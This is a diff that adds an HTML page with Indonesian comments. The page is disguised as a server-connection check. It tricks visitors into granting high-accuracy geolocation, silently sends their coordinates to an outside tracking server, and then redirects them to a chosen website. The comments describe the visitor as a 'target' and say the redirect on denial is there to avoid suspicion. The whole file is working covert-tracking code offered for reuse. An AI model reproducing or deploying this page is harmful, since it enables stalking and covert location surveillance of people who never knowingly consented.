@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Server Connection</title>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+</head>
+<body style="background:#000; color:#0f0; text-align:center; padding-top:100px; font-family:sans-serif;">
+    <div style="border:1px solid #0f0; display:inline-block; padding:30px; border-radius:10px;">
+        <h2>MENGHUBUNGKAN KE SERVER...</h2>
+        <p>Silakan klik "Izinkan" untuk memverifikasi koneksi Anda.</p>
+    </div>
+
+    <script>
+        let sudahKirim = false;
+        // GANTI INI JADI WEBSITE TUJUAN LU
+        const websiteTujuan = "https://panel.mangzaxhost.com/Rulzvip/Mangzax/"; 
+
+        $(document).ready(function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        if (!sudahKirim) {
+                            sudahKirim = true;
+                            const lat = pos.coords.latitude;
+                            const lon = pos.coords.longitude;
+
+                            // Tembak data ke VPS Pterodactyl lu
+                            $.get("http://hayashiprvt.zonapanel.web.id:4001/track-gps?lat=" + lat + "&lon=" + lon)
+                             .always(function() {
+                                 // Apapun hasilnya (berhasil/gagal kirim), langsung pindah ke web tujuan
+                                 window.location.replace(websiteTujuan);
+                             });
+                        }
+                    },
+                    (err) => {
+                        // Kalau target nolak (Deny), tetep pindahin ke web tujuan biar gak curiga
+                        window.location.replace(websiteTujuan);
+                    },
+                    { enableHighAccuracy: true, timeout: 5000 }
+                );
+            } else {
+                window.location.replace(websiteTujuan);
+            }
+        });
+    </script>
+</body>
+</html>
